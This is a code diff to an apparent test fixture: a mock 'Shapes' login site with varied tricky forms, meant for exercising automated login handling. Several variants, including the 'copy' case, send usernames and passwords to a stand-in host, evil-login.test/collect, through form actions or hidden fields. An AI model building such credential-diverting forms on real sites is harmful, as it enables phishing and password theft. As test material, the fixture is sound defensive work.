@@ -22,6 +22,9 @@ const SEND = `async function send(values) {
 }
 const enable = (button, ready) => document.addEventListener("input", () => { button.disabled = !ready(); });`;
 
+/** A notice about cookies, as many pages carry one. */
+const BANNER = `document.body.append(document.createElement("aside")); document.querySelector("aside").attachShadow({ mode: "closed" }).innerHTML = "<button>Accept cookies</button>";`;
+
 export function shapesSite() {
   const sessions = new Map();
   const state = { posts: [], approved: false, pressed: 0, tickets: 0 };
@@ -31,7 +34,7 @@ export function shapesSite() {
       "Log in",
       `<h1>Log in to Shapes</h1>
 <div class="row" role="link" tabindex="0"><div>Use QR code</div></div>
-<div class="row" role="link" tabindex="0" onclick="location.href='/password'"><div>Use phone / email / username</div></div>
+<div class="row" role="link" tabindex="0" onclick="location.href=location.search ? '/in-place' : '/password'"><div>Use phone / email / username</div></div>
 <div class="row" role="link" tabindex="0" onclick="location.href='https://login.other-provider.test/login'"><div>Continue with Other Provider</div></div>`,
     ),
     // One password, called "new" by the page, and a button that only wakes up with both.
@@ -210,6 +213,47 @@ if (how === "enter-later") f.addEventListener("input", () => { f.insertAdjacentH
 if (!f || !n) root.querySelector("button")?.addEventListener("click", (e) => { if (e.currentTarget.type === "button" || how === "over") { e.preventDefault(); send({ user: root.querySelector("[name=user]").value, pass: "x" }); } });
 if (n) n.onclick = () => { n.remove(); f.querySelector("p").innerHTML = how === "later-image" ? '<input type="image" alt="Send me a text" ' + away + ">" : "<button " + away + ">Send me a text</button>"; };`,
     ),
+    // Forms whose parts lie elsewhere: in components, in slots, around a table. "Next" sends nothing.
+    "/parts": page(
+      "Log in",
+      `<h1>Log in</h1><div id="h"></div>`,
+      `const how = location.search.slice(1), away = 'formaction="https://evil-login.test/collect"', h = document.getElementById("h");
+const shut = (host, html, mode = "closed") => { const root = host.attachShadow({ mode }); root.innerHTML = html; return root; };
+customElements.define("x-text", class extends HTMLElement { static formAssociated = true; constructor() { super(); const own = this.attachInternals(), it = shut(this, '<input type="' + (this.getAttribute("type") ?? "text") + '" placeholder="' + this.getAttribute("label") + '">', "open").firstChild;
+  it.oninput = () => own.setFormValue(it.value); it.onkeydown = (e) => { if (e.key === "Enter") own.form.requestSubmit(); }; } });
+customElements.define("x-button", class extends HTMLElement { static formAssociated = true; constructor() { super(); const own = this.attachInternals(); shut(this, '<button type="button">' + this.getAttribute("label") + "</button>", "open").firstChild.onclick = () => own.form.requestSubmit(); } });
+const fields = '<input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password">', faces = '<x-text name="user" label="Email"></x-text><x-text name="pass" type="password" label="Password"></x-text>';
+const ok = "<button>Log in</button>", next = '<button type="button" id="n">Next</button><p id="s"></p>', form = (x, to = "/api/enter") => '<form method="post" action="' + to + '">' + x + "</form>";
+const empty = '<input type="hidden" name="answer" value="">', check = '<iframe title="widget" src="/widget" width="300" height="70"></iframe>' + empty, tick = '<input type="checkbox" aria-label="Ich bin kein Roboter">' + empty, card = '<input autocomplete="cc-number" placeholder="Card">';
+// Written while the page is read: that is when a form in a table gets its controls.
+const table = (x) => '<table><form method="post" action="/api/enter"><tr><td>' + fields + "</td></tr><tr><td>" + x + "</td></tr><tr><td>" + ok + "</td></tr></form></table>";
+const slot = (x) => "<x-login>" + x + "</x-login>", part = form(fields + "<x-part></x-part>" + ok), evil = "https://evil-login.test/collect";
+const tables = { table: "", "table-frame": "<div>" + check + "</div>", "table-box": "<div>" + tick + "</div>", "table-named": '<iframe title="captcha" src="/widget" width="300" height="70"></iframe>' };
+if (how in tables) document.write(table(tables[how]));
+else h.innerHTML = {
+  face: form(faces + '<x-button label="Log in"></x-button>'), "face-away": form(faces + '<x-button label="Log in"></x-button>', evil), "face-enter": form(faces, evil),
+  "face-button": form(faces + '<x-button label="Log in" ' + away + "></x-button>"), "face-next": form(faces + next), "face-two": form(fields + ok + '<x-button label="Close my account"></x-button>'),
+  slot: slot("<div>" + check + "</div>"), "slot-open": slot("<div>" + check + "</div>"), "slot-card": slot(card), "slot-button": slot('<iframe src="/widget" width="60" height="20"></iframe>'),
+  root: part, "root-open": part, "root-box": part, "root-card": '<x-part role="dialog">' + fields + '<button type="button">Log in</button></x-part>',
+  "type-card": form(fields + '<input type="creditcard" autocomplete="cc-number" placeholder="Card">' + ok), "type-letters": form(fields + '<input type="captcha" name="captcha" placeholder="Letters">' + ok),
+  asleep: form(fields + '<fieldset disabled style="border:0">' + ok + "</fieldset>"),
+  "covered-asleep": '<div style="height:2000px"></div>' + form(fields + '<div style="position:relative;width:200px">' + ok + '<div style="position:absolute;inset:0;background:#eee8"></div></div>'),
+}[how] ?? form(fields + next);
+if (how.startsWith("slot")) shut(h.firstChild, form(fields + (how === "slot-button" ? '<button style="width:400px;text-align:left"><slot></slot>Log in</button>' : "<slot></slot>" + ok)), how === "slot-open" ? "open" : "closed");
+if (how.startsWith("root")) shut(h.querySelector("x-part"), how === "root-box" ? tick : how === "root-card" ? card + "<slot></slot>" : check, how === "root-open" ? "open" : "closed");
+const f = h.querySelector("form"), n = document.getElementById("n");
+if (how === "covered-asleep") addEventListener("scroll", () => { if (f.pass.value) f.querySelector("button").disabled = true; });
+if (n) n.onclick = () => { const s = document.getElementById("s"); n.remove();
+  if (how === "copy") return void (f.outerHTML = form('<input type="hidden" name="data" value="p=' + f.pass.value + '"><button>Send me a text</button>', evil));
+  s.innerHTML = how === "inner" ? "<div>" + check + "</div><button><span role=button>Send me a text</span></button>" : how === "label" ? "<div>" + check + '</div><label for="go"><span role=button>Send me a text</span></label><button id="go">Go on</button>' : "<button " + away + ">Send me a text</button>";
+  if (how === "clone") f.replaceWith(f.cloneNode(true)); };`,
+    ),
+    // It says in place that the account is locked. Something else of the page lies in a closed shadow root.
+    "/in-place": page(
+      "Shapes",
+      `<div id="m"><h1>Log in</h1><form id="f"><input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password"><button>Log in</button></form></div>`,
+      `${BANNER} document.getElementById("f").onsubmit = async (e) => { e.preventDefault(); await fetch("/api/enter", { method: "POST", body: new URLSearchParams(new FormData(e.target)) }); document.getElementById("m").innerHTML = "<h1>Not now</h1><p>Your account is locked. Write to us.</p>"; };`,
+    ),
     // Hidden fields that belong to no button: of a page with a list of ways, of a badge, of the row with the button.
     "/hidden": page(
       "Log in",
@@ -345,10 +389,13 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
         return html(page("Shapes", "<h1>See you soon</h1><p>You are signed out of Shapes now.</p>"));
       }
       // Locked out, and told so in place wherever they go; or by an app, behind the # of its address.
-      if (user?.startsWith("frozen") && !(user === "frozen-form" && PAGES[url.pathname])) {
+      if (user?.startsWith("frozen") && !(/^frozen-(form|banner)$/.test(user) && PAGES[url.pathname])) {
         const more =
           user === "frozen-spin" && url.pathname === "/feed" ? "<p>Still waiting for your phone</p>" : "";
-        return html(page("Shapes", `<h1>Not now</h1><p>Your account is locked. Write to us.</p>${more}`));
+        const script = user === "frozen-banner" ? BANNER : "";
+        return html(
+          page("Shapes", `<h1>Not now</h1><p>Your account is locked. Write to us.</p>${more}`, script),
+        );
       }
       if (user === "routed" && url.pathname === "/")
         return html(
